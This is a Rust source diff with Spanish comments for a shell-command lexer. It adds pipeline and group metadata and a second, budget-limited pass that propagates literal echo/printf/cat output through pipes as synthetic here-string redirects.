@@ -39,6 +39,7 @@
 //!   `New` si algún nivel tuvo productor literal en tubería.
 
 use std::collections::{HashMap, HashSet};
+use std::rc::Rc;
 
 /// Tope compartido de profundidad para toda anidación del lexer (D11).
 pub(crate) const MAX_DEPTH: usize = 32;
@@ -58,6 +59,32 @@ pub(crate) const LEXER_BUDGET_MULTIPLIER: usize = 64;
 /// los tres motores (D11).
 pub(crate) const TRUNCATED_SENTINEL: &str = "__ak_shell_truncated__";
 
+/// Etapa de una tubería identificada en [`Parsed::pipe_stages`].
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Hash)]
+pub(crate) struct PipeStage {
+    pub(crate) pipe_id: u32,
+    pub(crate) stage: u32,
+}
+
+/// Tipo de grupo compuesto emitido por [`LexMode::New`] en [`Parsed::groups`].
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Hash)]
+pub(crate) enum GroupKind {
+    Brace,
+    Subshell,
+    If,
+    Loop,
+    Case,
+    Function,
+}
+
+/// Metadatos de un grupo compuesto en [`Parsed::groups`].
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Hash)]
+pub(crate) struct GroupInfo {
+    pub(crate) kind: GroupKind,
+    pub(crate) parent: Option<u32>,
+    pub(crate) stage: PipeStage,
+}
+
 /// Resultado de analizar un comando de shell.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub(crate) struct Parsed {
@@ -66,6 +93,11 @@ pub(crate) struct Parsed {
     /// Verdadero si apareció una construcción ambigua entre shells reales (p. ej. `'` o `$'`
     /// dentro de `"${…}"`) y `commands` contiene la unión de las dos lecturas.
     pub(crate) ambiguous: bool,
+    /// Bosque compacto de grupos compuestos del análisis (`LexMode::New`; vacío en `Legacy`).
+    pub(crate) groups: Vec<GroupInfo>,
+    /// Cantidad de etapas (`>= 1`) de cada tubería identificada en el análisis (`LexMode::New`;
+    /// vacío en `Legacy`).
+    pub(crate) pipe_stages: Vec<u32>,
 }
 
 /// Un comando simple: su `argv` sin redirecciones, sus redirecciones aparte y el operador con
@@ -76,8 +108,18 @@ pub(crate) struct SimpleCommand {
     pub(crate) redirects: Vec<Redirect>,
     pub(crate) terminator: Terminator,
     /// Verdadero si este comando alimenta una tubería hacia el comando siguiente (ya sea por su
-    /// propio terminador `|`/`|&` o porque pertenece a un grupo `(…)` o `{ …; }` seguido de `|`).
+    /// propio terminador `|`/`|&` o porque pertenece a un grupo seguido de `|`).
     pub(crate) piped_to_next: bool,
+    /// Valor de `piped_to_next` producido por la base (`is_pipe` / `brace_starts` /
+    /// `last_closed_group`) antes de ampliarlo con el grafo. Lo usa la pasada base de
+    /// [`with_piped_stdin_in_place`] para coincidir exactamente con `main` (T-22c-2b-1).
+    pub(crate) piped_base: bool,
+    /// Índice en [`Parsed::groups`] del grupo compuesto más interno que contiene a este comando
+    /// (`None` en el nivel raíz, en `Legacy` y en marcadores puramente sintácticos).
+    pub(crate) group: Option<u32>,
+    /// Tubería y etapa de este comando dentro de su ámbito (`None` en `Legacy` y en marcadores
+    /// puramente sintácticos).
+    pub(crate) stage: Option<PipeStage>,
 }
 
 impl SimpleCommand {
@@ -118,6 +160,9 @@ pub(crate) struct Redirect {
     /// Verdadero si esta redirección fue sintetizada por [`with_piped_stdin`] a partir de un
     /// productor literal aguas arriba en una tubería (`false` en todo lo que arma el lexer).
     pub(crate) synthetic: bool,
+    /// Verdadero únicamente si este sintético fue agregado por la pasada exacta sobre el grafo
+    /// (`false` en redirecciones reales y en sintéticos de la pasada base de `main`).
+    pub(crate) exact_only: bool,
 }
 
 impl Redirect {
@@ -250,45 +295,97 @@ pub(crate) fn parse_with_mode(src: &str, mode: LexMode) -> Parsed {
     }
 }
 
-/// Helper único para los puntos de evaluación de comandos de los tres motores (T-22c-2b-1 D1):
-/// analiza `src` con [`parse_with_mode`] y, si `piped_stdin` está activo en [`LexMode::New`],
-/// propaga las entradas literales por tubería con [`with_piped_stdin_in_place`] antes de evaluar
-/// (y antes de anexar redirecciones heredadas), acumulando el trabajo de sintéticos
-/// (`work_bytes`, `work_count`) a lo largo de toda la lectura con tope `4×` sobre
-/// `read_input_bytes`. Desbordar los topes de sintéticos no marca `truncated`: descarta los
-/// sintéticos de la tubería en curso (y al agotarse el trabajo impide generar más sintéticos en el
-/// resto de la lectura) dejándola como en `main`.
+/// Contadores acumulados de trabajo de sintéticos para una pasada a lo largo de toda la lectura.
+#[derive(Debug, Default, Clone, Copy)]
+pub(crate) struct SyntheticWork {
+    pub(crate) bytes: usize,
+    pub(crate) count: usize,
+    pub(crate) limited: bool,
+}
+
+impl SyntheticWork {
+    pub(crate) fn is_used(&self) -> bool {
+        self.bytes > 0 || self.count > 0
+    }
+
+    pub(crate) fn is_limited(&self) -> bool {
+        self.limited
+    }
+}
+
+/// Modo de propagación de entrada por tubería en [`parse_for_eval`].
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+pub(crate) enum PipedEvalMode {
+    /// Sin propagación de entrada por tubería (lectura 1 o `Legacy`).
+    Off,
+    /// Dos pasadas normales: pasada base sobre `base_work` y pasada exacta sobre `exact_work`.
+    Both,
+    /// Evaluando un sintético agregado solo por la pasada exacta: ambas pasadas cobran contra
+    /// `exact_work` y nunca tocan `base_work`.
+    ExactOnly,
+    /// Solo pasada base (idéntica a `main`): respaldo S3 y tests de piso.
+    BaseOnly,
+}
+
+/// Helper único para los puntos de evaluación de comandos de los tres motores (T-22c-2b-1 D1 +
+/// T-22c-2b-2b): analiza `src` con [`parse_with_mode`] y, si `piped_mode` no es
+/// [`PipedEvalMode::Off`] en [`LexMode::New`], propaga las entradas literales por tubería con
+/// contabilidad separada (`base_work` / `exact_work`) antes de evaluar y antes de anexar
+/// redirecciones heredadas. Desbordar los topes de sintéticos no marca `truncated`.
 pub(crate) fn parse_for_eval(
     src: &str,
     mode: LexMode,
-    piped_stdin: bool,
+    piped_mode: PipedEvalMode,
     read_input_bytes: usize,
-    work_bytes: &mut usize,
-    work_count: &mut usize,
+    base_work: &mut SyntheticWork,
+    exact_work: &mut SyntheticWork,
 ) -> Parsed {
     let mut parsed = parse_with_mode(src, mode);
-    if parsed.truncated || !piped_stdin || mode != LexMode::New {
+    if parsed.truncated || piped_mode == PipedEvalMode::Off || mode != LexMode::New {
         return parsed;
     }
-    let _ = with_piped_stdin_in_place(
-        &mut parsed.commands,
-        src.len(),
-        read_input_bytes,
-        work_bytes,
-        work_count,
-    );
+    match piped_mode {
+        PipedEvalMode::Off => {}
+        PipedEvalMode::BaseOnly => {
+            let _ = with_piped_stdin_base_in_place(
+                &mut parsed.commands,
+                src.len(),
+                read_input_bytes,
+                base_work,
+            );
+        }
+        PipedEvalMode::Both => {
+            let _ = with_piped_stdin_in_place(
+                &mut parsed,
+                src.len(),
+                read_input_bytes,
+                base_work,
+                exact_work,
+            );
+        }
+        PipedEvalMode::ExactOnly => {
+            let _ = with_piped_stdin_exact_only_in_place(
+                &mut parsed,
+                src.len(),
+                read_input_bytes,
+                exact_work,
+            );
+        }
+    }
     parsed
 }
 
-/// Verdadero si algún comando de `commands` alimenta una tubería (`piped_to_next`) y es un
-/// productor literal (`echo`, `printf` o `cat` con here-string/here-doc propio).
+/// Verdadero si algún comando de `commands` alimenta una tubería y es un productor literal (`echo`,
+/// `printf` o `cat` con here-string/here-doc propio) según la regla base de `main` (`piped_base` +
+/// productor base) o según la regla ampliada (`piped_to_next` + productor nuevo).
 ///
 /// Sin asignaciones: si es falso en toda la lectura `New`, `with_piped_stdin` no agregaría ninguna
 /// redirección sintética en ningún nivel y la lectura 3 sería idéntica a la lectura 1.
 pub(crate) fn has_piped_producer(commands: &[SimpleCommand]) -> bool {
-    commands
-        .iter()
-        .any(|cmd| cmd.piped_to_next && is_literal_producer(cmd))
+    commands.iter().any(|cmd| {
+        (cmd.piped_base && is_literal_producer_base(cmd))
+            || (cmd.piped_to_next && is_literal_producer(cmd))
+    })
 }
 
 fn is_shell_var_assignment(word: &str) -> bool {
@@ -304,10 +401,10 @@ fn is_shell_var_assignment(word: &str) -> bool {
         && bytes.all(|b| b.is_ascii_alphanumeric() || b == b'_')
 }
 
-/// Devuelve `(nombre_base, args)` del comando tras saltear palabras clave del shell, asignaciones
-/// iniciales (`NOMBRE=valor` o `NOMBRE+=valor`) y los prefijos `time [-p]`, `command [-p]` y
-/// `builtin`.
-fn producer_command(cmd: &SimpleCommand) -> Option<(&str, &[String])> {
+/// Versión exacta de `main` (T-22c-2b-1) de [`producer_command`] para la pasada base: saltea solo
+/// `{`, `(`, `!`, `then`, `do`, `else`, `elif`, `builtin`, asignaciones y `time [-p]` /
+/// `command [-p]`.
+fn producer_command_base(cmd: &SimpleCommand) -> Option<(&str, &[String])> {
     let mut i = 0;
     while let Some(w) = cmd.words.get(i) {
         let s = w.as_str();
@@ -329,6 +426,74 @@ fn producer_command(cmd: &SimpleCommand) -> Option<(&str, &[String])> {
     let first = cmd.words.get(i)?;
     let base = first.rsplit('/').next().unwrap_or(first);
     Some((base, &cmd.words[i + 1..]))
+}
+
+/// Devuelve `(nombre_base, args)` del comando tras saltear palabras clave del shell, asignaciones
+/// iniciales (`NOMBRE=valor` o `NOMBRE+=valor`) y los prefijos `time [-p]… [--]`,
+/// `command [-p]… [--]`, `builtin`, `for`/`select <v> do`, `function <n>` y `coproc [NOMBRE]`.
+fn producer_command(cmd: &SimpleCommand) -> Option<(&str, &[String])> {
+    let words = &cmd.words;
+    if let [single] = words.as_slice() {
+        let base = if single.as_bytes().contains(&b'/') {
+            single.rsplit('/').next().unwrap_or(single)
+        } else {
+            single.as_str()
+        };
+        return matches!(base, "echo" | "printf" | "cat").then_some((base, &[][..]));
+    }
+    let mut i = 0;
+    while let Some(w) = words.get(i) {
+        let s = w.as_str();
+        if matches!(
+            s,
+            "{" | "("
+                | "!"
+                | "if"
+                | "elif"
+                | "then"
+                | "else"
+                | "do"
+                | "while"
+                | "until"
+                | "builtin"
+        ) || is_shell_var_assignment(s)
+            || (matches!(s, "}" | "fi" | "done" | "esac") && i + 1 < words.len())
+        {
+            i += 1;
+        } else if matches!(s, "time" | "command") {
+            i += 1;
+            while words.get(i).map(String::as_str) == Some("-p") {
+                i += 1;
+            }
+            if words.get(i).map(String::as_str) == Some("--") {
+                i += 1;
+                if s == "command" {
+                    break;
+                }
+            }
+        } else if matches!(s, "for" | "select")
+            && words.get(i + 2).map(String::as_str) == Some("do")
+        {
+            i += 3;
+        } else if s == "function" && words.get(i + 1).is_some_and(|n| is_valid_func_name(n)) {
+            i += 2;
+        } else if s == "coproc" {
+            i += 1;
+            if words.get(i).is_some_and(|n| is_shell_ident(n))
+                && matches!(
+                    words.get(i + 1).map(String::as_str),
+                    Some("{" | "if" | "while" | "until" | "for" | "select")
+                )
+            {
+                i += 1;
+            }
+        } else {
+            break;
+        }
+    }
+    let first = words.get(i)?;
+    let base = first.rsplit('/').next().unwrap_or(first);
+    Some((base, &words[i + 1..]))
 }
 
 /// Costo base que cada motor cobra al presupuesto al evaluar un here-string sintético como código
@@ -563,8 +728,8 @@ fn render_printf(fmt: &str, rest: &[String]) -> String {
     out
 }
 
-fn is_literal_producer(cmd: &SimpleCommand) -> bool {
-    let Some((base, args)) = producer_command(cmd) else {
+fn is_literal_producer_base(cmd: &SimpleCommand) -> bool {
+    let Some((base, args)) = producer_command_base(cmd) else {
         return false;
     };
     match base {
@@ -591,14 +756,9 @@ fn is_literal_producer(cmd: &SimpleCommand) -> bool {
     }
 }
 
-/// Extrae los textos literales que produce `cmd` por stdout si es un productor literal (`echo`,
-/// `printf` o `cat` sin operandos de archivo con here-string/here-doc propio).
-///
-/// Devuelve `None` si `cmd` no es un productor literal (atraviesa la tubería); devuelve
-/// `Some(texts)` si sí lo es (aunque `texts` esté vacío, p. ej. `echo` sin argumentos, para que
-/// corte la propagación de tuberías previas).
-fn literal_producer_texts(cmd: &SimpleCommand) -> Option<Vec<String>> {
-    let (base, args) = producer_command(cmd)?;
+/// Versión exacta de `main` (T-22c-2b-1) de `literal_producer_texts` para la pasada base.
+fn literal_producer_texts_base(cmd: &SimpleCommand) -> Option<Vec<String>> {
+    let (base, args) = producer_command_base(cmd)?;
     match base {
         "echo" => {
             let mut start = 0;
@@ -686,42 +846,465 @@ fn literal_producer_texts(cmd: &SimpleCommand) -> Option<Vec<String>> {
     }
 }
 
+fn is_literal_producer(cmd: &SimpleCommand) -> bool {
+    let Some((base, args)) = producer_command(cmd) else {
+        return false;
+    };
+    match base {
+        "echo" | "printf" => true,
+        "cat" => {
+            let mut after_ddash = false;
+            let has_file_operand = args.iter().any(|a| {
+                if !after_ddash && a == "--" {
+                    after_ddash = true;
+                    return false;
+                }
+                if after_ddash {
+                    a != "-"
+                } else {
+                    !a.starts_with('-')
+                }
+            });
+            !has_file_operand
+                && cmd.redirects.iter().any(|r| {
+                    (r.op == RedirectOp::HereString && !r.synthetic) || r.heredoc.is_some()
+                })
+        }
+        _ => false,
+    }
+}
+
+/// Extrae e interna en `pool` los textos literales que produce `cmd` por stdout si es un productor
+/// literal (`echo`, `printf` o `cat` sin operandos de archivo con here-string/here-doc propio).
+///
+/// Devuelve `false` si `cmd` no es un productor literal (atraviesa la tubería); devuelve `true` si
+/// sí lo es (aunque `out` quede vacío, p. ej. `echo` sin argumentos, para cortar la propagación de
+/// tuberías previas). Evita asignar `Vec<String>` o clonar cadenas ya presentes en `pool`.
+fn collect_literal_producer_ids(
+    cmd: &SimpleCommand,
+    pool: &mut TextPool,
+    out: &mut Vec<u32>,
+) -> bool {
+    let Some((base, args)) = producer_command(cmd) else {
+        return false;
+    };
+    match base {
+        "echo" => {
+            let mut start = 0;
+            while let Some(a) = args.get(start) {
+                if a.starts_with('-')
+                    && a.len() > 1
+                    && a[1..].bytes().all(|b| matches!(b, b'n' | b'e' | b'E'))
+                {
+                    start += 1;
+                } else {
+                    break;
+                }
+            }
+            let rest = &args[start..];
+            match rest {
+                [] => {}
+                [single] => {
+                    if !single.is_empty() {
+                        out.push(pool.intern_str(single));
+                    }
+                }
+                _ => {
+                    let joined = rest.join(" ");
+                    if !joined.is_empty() {
+                        out.push(pool.intern_owned(joined));
+                    }
+                }
+            }
+            true
+        }
+        "printf" => {
+            let args = if args.first().map(String::as_str) == Some("--") {
+                &args[1..]
+            } else {
+                args
+            };
+            if args.is_empty() {
+                return true;
+            }
+            let rest = &args[1..];
+            let rendered = render_printf(&args[0], rest);
+            if !rendered.is_empty() {
+                out.push(pool.intern_owned(rendered));
+            }
+            if !rest.is_empty() {
+                let after_space = rest.join(" ");
+                if !after_space.is_empty() {
+                    let id = pool.intern_owned(after_space);
+                    if !out.contains(&id) {
+                        out.push(id);
+                    }
+                }
+                if rest.len() > 1 {
+                    let after_nl = rest.join("\n");
+                    if !after_nl.is_empty() {
+                        let id = pool.intern_owned(after_nl);
+                        if !out.contains(&id) {
+                            out.push(id);
+                        }
+                    }
+                }
+            }
+            true
+        }
+        "cat" => {
+            let mut after_ddash = false;
+            let has_file_operand = args.iter().any(|a| {
+                if !after_ddash && a == "--" {
+                    after_ddash = true;
+                    return false;
+                }
+                if after_ddash {
+                    a != "-"
+                } else {
+                    !a.starts_with('-')
+                }
+            });
+            if has_file_operand {
+                return false;
+            }
+            let mut has_inline_input = false;
+            let use_set = cmd.redirects.len() >= 16;
+            let mut seen: Option<HashSet<u32>> = use_set.then(|| HashSet::with_capacity(16));
+            for r in &cmd.redirects {
+                if r.op == RedirectOp::HereString && !r.synthetic {
+                    has_inline_input = true;
+                    if !r.target.is_empty() {
+                        let id = pool.intern_str(&r.target);
+                        if let Some(s) = &mut seen {
+                            if s.insert(id) {
+                                out.push(id);
+                            }
+                        } else if !out.contains(&id) {
+                            out.push(id);
+                        }
+                    }
+                }
+                if let Some(hd) = &r.heredoc {
+                    has_inline_input = true;
+                    if !hd.body.is_empty() {
+                        let id = pool.intern_str(&hd.body);
+                        if let Some(s) = &mut seen {
+                            if s.insert(id) {
+                                out.push(id);
+                            }
+                        } else if !out.contains(&id) {
+                            out.push(id);
+                        }
+                    }
+                }
+            }
+            has_inline_input
+        }
+        _ => false,
+    }
+}
+
+#[derive(Clone)]
+struct StageMany {
+    order: Vec<u32>,
+    seen: Option<HashSet<u32>>,
+}
+
+/// Conjunto ordenado de identificadores de texto para la salida de una etapa de tubería.
+/// Sin asignaciones en el heap para 0 o 1 textos (el caso común), y con reutilización `O(1)`
+/// mediante [`Rc`] cuando una etapa intermedia solo reenvía la salida de la anterior.
+#[derive(Default)]
+enum StageSet {
+    #[default]
+    Empty,
+    One(u32),
+    Many(Rc<StageMany>),
+}
+
+impl StageSet {
+    #[inline]
+    fn as_slice(&self) -> &[u32] {
+        match self {
+            Self::Empty => &[],
+            Self::One(id) => std::slice::from_ref(id),
+            Self::Many(m) => &m.order,
+        }
+    }
+
+    #[inline]
+    fn insert(&mut self, id: u32) {
+        match self {
+            Self::Empty => *self = Self::One(id),
+            Self::One(existing) => {
+                if *existing != id {
+                    *self = Self::Many(Rc::new(StageMany {
+                        order: vec![*existing, id],
+                        seen: None,
+                    }));
+                }
+            }
+            Self::Many(m) => {
+                let m = Rc::make_mut(m);
+                if let Some(seen) = &mut m.seen {
+                    if seen.insert(id) {
+                        m.order.push(id);
+                    }
+                } else if !m.order.contains(&id) {
+                    m.order.push(id);
+                    if m.order.len() >= 16 {
+                        m.seen = Some(m.order.iter().copied().collect());
+                    }
+                }
+            }
+        }
+    }
+}
+
+#[derive(Default)]
+struct TextPool {
+    texts: Vec<String>,
+    index: HashMap<String, u32>,
+}
+
+impl TextPool {
+    #[inline]
+    fn intern_str(&mut self, text: &str) -> u32 {
+        if let Some(&id) = self.index.get(text) {
+            return id;
+        }
+        let id = u32::try_from(self.texts.len()).unwrap_or(u32::MAX);
+        let owned = text.to_owned();
+        self.texts.push(owned.clone());
+        self.index.insert(owned, id);
+        id
+    }
+
+    #[inline]
+    fn intern_owned(&mut self, text: String) -> u32 {
+        if let Some(&id) = self.index.get(text.as_str()) {
+            return id;
+        }
+        let id = u32::try_from(self.texts.len()).unwrap_or(u32::MAX);
+        self.texts.push(text.clone());
+        self.index.insert(text, id);
+        id
+    }
+
+    #[inline]
+    fn get_id(&self, text: &str) -> Option<u32> {
+        self.index.get(text).copied()
+    }
+
+    #[inline]
+    fn get_str(&self, id: u32) -> &str {
+        &self.texts[id as usize]
+    }
+}
+
+#[derive(Default)]
+struct UnitRecord {
+    touched: Vec<(usize, usize)>,
+    added_bytes: usize,
+    added_count: usize,
+}
+
+/// Helper solo para tests (propiedad en `lib.rs`): devuelve los textos literales de `cmd`.
+#[cfg(test)]
+pub(crate) fn literal_producer_texts_for_test(cmd: &SimpleCommand) -> Vec<String> {
+    let mut pool = TextPool::default();
+    let mut ids = Vec::new();
+    let _ = collect_literal_producer_ids(cmd, &mut pool, &mut ids);
+    ids.into_iter()
+        .map(|id| pool.get_str(id).to_owned())
+        .collect()
+}
+
+/// Precalcula para cada grupo el `pipe_id` de su tubería raíz (`None` para `Function` o grupos no
+/// entubados sin ancestro entubado). Dos tuberías hermanas dentro de un grupo no entubado son
+/// unidades independientes.
+pub(crate) fn compute_group_top_pipes(
+    groups: &[GroupInfo],
+    pipe_stages: &[u32],
+) -> Vec<Option<u32>> {
+    let mut group_top_pipe: Vec<Option<u32>> = Vec::with_capacity(groups.len());
+    for g in groups {
+        let top = if g.kind == GroupKind::Function {
+            None
+        } else {
+            g.parent
+                .and_then(|q| group_top_pipe.get(q as usize).copied().flatten())
+                .or_else(|| {
+                    pipe_stages
+                        .get(g.stage.pipe_id as usize)
+                        .is_some_and(|&stages| stages > 1)
+                        .then_some(g.stage.pipe_id)
+                })
+        };
+        group_top_pipe.push(top);
+    }
+    group_top_pipe
+}
+
 /// Agrega here-strings sintéticos (`Redirect.synthetic = true`) a cada comando que recibe entrada
 /// por tubería desde productores literales (`echo`, `printf`, `cat` con here-string/here-doc),
-/// atravesando filtros intermedios (`tee`, `sed`, `cat archivo`) y cortando en productores cuyo
-/// terminador es `|` o `|&` (sin cortar entre hermanos de un grupo `{ …; } |` o `( … ) |`).
+/// ejecutando dos pasadas en orden:
+/// 1. Pasada base (`main`, T-22c-2b-1): algoritmo `incoming`/`staged` sobre `piped_base` y
+///    `producer_command_base`, con los mismos topes y contadores de trabajo que `main`.
+/// 2. Pasada exacta (T-22c-2b-2b): una sola pasada lineal sobre el grafo (`groups`, `pipe_stages`,
+///    `group`/`stage`), que **solo agrega** textos que todavía no estén en `redirects` (reales o
+///    sintéticos de la pasada base), con contabilidad propia y separada (`exact_work` y tope de
+///    propagación por unidad). Si desborda, revierte solo sus propios agregados de esa unidad.
 ///
-/// Aplica dos topes de retención locales a la llamada (`16 * call_input_bytes + 4096` bytes reales
-/// y `call_input_bytes / 2 + 256` redirecciones) y un tope de trabajo acumulado por lectura de
-/// `4×` sobre `read_input_bytes`. Al desbordar cualquiera, quita a la tubería de nivel superior en
-/// curso todos los sintéticos que recibió y no le agrega ninguno más (las anteriores conservan los
-/// suyos y las siguientes vuelven a recibir salvo que se haya agotado el tope de trabajo, en cuyo
-/// caso ninguna llamada posterior de esa lectura genera sintéticos). Devuelve cuántas tuberías se
-/// descartaron (nunca marca `truncated`).
+/// Por construcción, los sintéticos de cada comando comienzan con los de la pasada base en su mismo
+/// orden (superconjunto estricto: ninguna fila puede bajar respecto de `main`). Devuelve la suma de
+/// tuberías/unidades descartadas entre ambas pasadas (nunca marca `truncated`).
 #[cfg_attr(not(test), allow(dead_code))]
-pub(crate) fn with_piped_stdin(
-    commands: &[SimpleCommand],
-    input_bytes: usize,
-) -> (Vec<SimpleCommand>, usize) {
-    let mut out = commands.to_vec();
-    let mut work_bytes = 0usize;
-    let mut work_count = 0usize;
+pub(crate) fn with_piped_stdin(parsed: &Parsed, input_bytes: usize) -> (Vec<SimpleCommand>, usize) {
+    let mut out = parsed.clone();
+    let mut base_work = SyntheticWork::default();
+    let mut exact_work = SyntheticWork::default();
     let dropped = with_piped_stdin_in_place(
         &mut out,
         input_bytes,
         input_bytes,
-        &mut work_bytes,
-        &mut work_count,
+        &mut base_work,
+        &mut exact_work,
     );
+    (out.commands, dropped)
+}
+
+/// Solo para tests: ejecuta únicamente la pasada base (idéntica a `main`, T-22c-2b-1).
+#[cfg(test)]
+pub(crate) fn with_piped_stdin_base(
+    parsed: &Parsed,
+    input_bytes: usize,
+) -> (Vec<SimpleCommand>, usize) {
+    let mut out = parsed.commands.clone();
+    let mut base_work = SyntheticWork::default();
+    let dropped =
+        with_piped_stdin_base_in_place(&mut out, input_bytes, input_bytes, &mut base_work);
     (out, dropped)
 }
 
+/// Solo para tests: ejecuta únicamente la pasada exacta sobre el grafo (sin pasada base).
+#[cfg(test)]
+pub(crate) fn with_piped_stdin_exact(
+    parsed: &Parsed,
+    input_bytes: usize,
+) -> (Vec<SimpleCommand>, usize) {
+    let mut out = parsed.clone();
+    let mut exact_work = SyntheticWork::default();
+    let dropped =
+        with_piped_stdin_exact_in_place(&mut out, input_bytes, input_bytes, &mut exact_work);
+    (out.commands, dropped)
+}
+
+/// Verdadero cuando el comando no tiene estructura que la pasada base no vea: no hay grupos, todo
+/// comando tiene `stage` con continuidad estricta, no hay `}` suelto,
+/// `piped_to_next == piped_base == (| o |&)` y todo productor entubado coincide entre
+/// `producer_command` y `producer_command_base`. En ese caso la pasada exacta se saltea incluso si
+/// la pasada base quedó limitada o revirtió una tubería, dejando exactamente el resultado de la
+/// pasada base sola.
+fn literal_producer_head<'a>(
+    p: Option<(&'a str, &'a [String])>,
+) -> Option<(&'a str, &'a [String])> {
+    p.filter(|(base, _)| matches!(*base, "echo" | "printf" | "cat"))
+}
+
+pub(crate) fn exact_pass_is_noop(parsed: &Parsed) -> bool {
+    if !parsed.groups.is_empty() {
+        return false;
+    }
+    let mut expected_next: Option<PipeStage> = None;
+    for c in &parsed.commands {
+        let Some(st) = c.stage else {
+            return false;
+        };
+        let stage_matches = match expected_next {
+            Some(exp) => st == exp,
+            None => st.stage == 0,
+        };
+        let producer_matches = !c.piped_to_next
+            || c.words.len() <= 1
+            || literal_producer_head(producer_command(c))
+                == literal_producer_head(producer_command_base(c));
+        if !stage_matches
+            || c.words.as_slice() == ["}"]
+            || c.piped_to_next != c.piped_base
+            || c.piped_base != matches!(c.terminator, Terminator::Pipe | Terminator::PipeAnd)
+            || !producer_matches
+        {
+            return false;
+        }
+        expected_next = if c.piped_base {
+            Some(PipeStage {
+                pipe_id: st.pipe_id,
+                stage: st.stage.saturating_add(1),
+            })
+        } else {
+            None
+        };
+    }
+    true
+}
+
 fn with_piped_stdin_in_place(
+    parsed: &mut Parsed,
+    call_input_bytes: usize,
+    read_input_bytes: usize,
+    base_work: &mut SyntheticWork,
+    exact_work: &mut SyntheticWork,
+) -> usize {
+    if parsed.commands.is_empty() {
+        return 0;
+    }
+    let base_dropped = with_piped_stdin_base_in_place(
+        &mut parsed.commands,
+        call_input_bytes,
+        read_input_bytes,
+        base_work,
+    );
+    if exact_pass_is_noop(parsed) {
+        return base_dropped;
+    }
+    let exact_dropped =
+        with_piped_stdin_exact_in_place(parsed, call_input_bytes, read_input_bytes, exact_work);
+    base_dropped.saturating_add(exact_dropped)
+}
+
+/// Igual que [`with_piped_stdin_in_place`], pero evaluando un subárbol que cuelga de un sintético
+/// `exact_only`: ambas pasadas cobran contra `exact_work` sin tocar nunca `base_work`.
+fn with_piped_stdin_exact_only_in_place(
+    parsed: &mut Parsed,
+    call_input_bytes: usize,
+    read_input_bytes: usize,
+    exact_work: &mut SyntheticWork,
+) -> usize {
+    if parsed.commands.is_empty() {
+        return 0;
+    }
+    let base_dropped = with_piped_stdin_base_in_place(
+        &mut parsed.commands,
+        call_input_bytes,
+        read_input_bytes,
+        exact_work,
+    );
+    if exact_pass_is_noop(parsed) {
+        return base_dropped;
+    }
+    let exact_dropped =
+        with_piped_stdin_exact_in_place(parsed, call_input_bytes, read_input_bytes, exact_work);
+    base_dropped.saturating_add(exact_dropped)
+}
+
+/// Pasada base idéntica a `main` (T-22c-2b-1): algoritmo `incoming`/`staged` sobre `piped_base`
+/// y `producer_command_base`.
+fn with_piped_stdin_base_in_place(
     commands: &mut [SimpleCommand],
     call_input_bytes: usize,
     read_input_bytes: usize,
-    work_bytes: &mut usize,
-    work_count: &mut usize,
+    base_work: &mut SyntheticWork,
 ) -> usize {
     let bytes_cap = call_input_bytes.saturating_mul(16).saturating_add(4096);
     let count_cap = (call_input_bytes / 2).saturating_add(256);
@@ -730,20 +1313,17 @@ fn with_piped_stdin_in_place(
         .saturating_add(4096)
         .saturating_mul(4);
     let work_count_cap = (read_input_bytes / 2).saturating_add(256).saturating_mul(4);
-    if *work_bytes > work_bytes_cap || *work_count > work_count_cap {
+    if base_work.bytes > work_bytes_cap || base_work.count > work_count_cap {
+        base_work.limited = true;
         return 0;
     }
-    // `incoming`: textos que entraron por la tubería a la etapa actual (lo único que se adjunta).
     let mut incoming: Vec<String> = Vec::new();
     let mut incoming_set: HashSet<String> = HashSet::new();
-    // `staged`: textos que producen los productores literales de la etapa actual.
     let mut staged: Vec<String> = Vec::new();
     let mut staged_set: HashSet<String> = HashSet::new();
     let mut stage_has_passthrough = false;
     let mut retained_bytes: usize = 0;
     let mut retained_count: usize = 0;
-    // Registro de sintéticos agregados en la tubería de nivel superior en curso (para revertirlos
-    // enteros al desbordar). Cada entrada es `(índice de comando, largo original de redirects)`.
     let mut pipeline_touched: Vec<(usize, usize)> = Vec::new();
     let mut pipeline_added_bytes: usize = 0;
     let mut pipeline_added_count: usize = 0;
@@ -771,7 +1351,7 @@ fn with_piped_stdin_in_place(
 
     for cmd_idx in 0..commands.len() {
         if pipeline_dropped {
-            if !commands[cmd_idx].piped_to_next {
+            if !commands[cmd_idx].piped_base {
                 pipeline_dropped = false;
                 pipeline_touched.clear();
                 pipeline_added_bytes = 0;
@@ -781,10 +1361,7 @@ fn with_piped_stdin_in_place(
         }
 
         let is_brace_close = commands[cmd_idx].words.as_slice() == ["}"];
-        let piped_to_next = commands[cmd_idx].piped_to_next;
-        // Si la etapa anterior era una subshell terminada en `;` o salto de línea antes de `) |`,
-        // ningún comando llevaba `RParen` ni `Pipe`: al llegar al consumidor (`!piped_to_next`),
-        // promovemos `staged` antes de adjuntar `incoming`.
+        let piped_to_next = commands[cmd_idx].piped_base;
         if !piped_to_next && !staged.is_empty() {
             promote_stage(
                 &mut incoming,
@@ -796,7 +1373,7 @@ fn with_piped_stdin_in_place(
         }
 
         let prod_texts = if piped_to_next && !is_brace_close {
-            literal_producer_texts(&commands[cmd_idx])
+            literal_producer_texts_base(&commands[cmd_idx])
         } else {
             None
         };
@@ -828,14 +1405,17 @@ fn with_piped_stdin_in_place(
                 if already_present {
                     continue;
                 }
-                *work_bytes = work_bytes.saturating_add(text.len());
-                *work_count = work_count.saturating_add(1);
+                base_work.bytes = base_work.bytes.saturating_add(text.len());
+                base_work.count = base_work.count.saturating_add(1);
                 let next_retained_bytes = retained_bytes.saturating_add(text.len());
                 let next_retained_count = retained_count.saturating_add(1);
-                let work_hit = *work_bytes > work_bytes_cap || *work_count > work_count_cap;
+                let work_hit = base_work.bytes > work_bytes_cap || base_work.count > work_count_cap;
                 let retained_hit =
                     next_retained_bytes > bytes_cap || next_retained_count > count_cap;
                 if work_hit || retained_hit {
+                    if work_hit {
+                        base_work.limited = true;
+                    }
                     for (idx, prev_len) in pipeline_touched.drain(..) {
                         commands[idx].redirects.truncate(prev_len);
                     }
@@ -867,6 +1447,7 @@ fn with_piped_stdin_in_place(
                     target: text.clone(),
                     heredoc: None,
                     synthetic: true,
+                    exact_only: false,
                 });
             }
         }
@@ -913,10 +1494,446 @@ fn with_piped_stdin_in_place(
     dropped_pipelines
 }
 
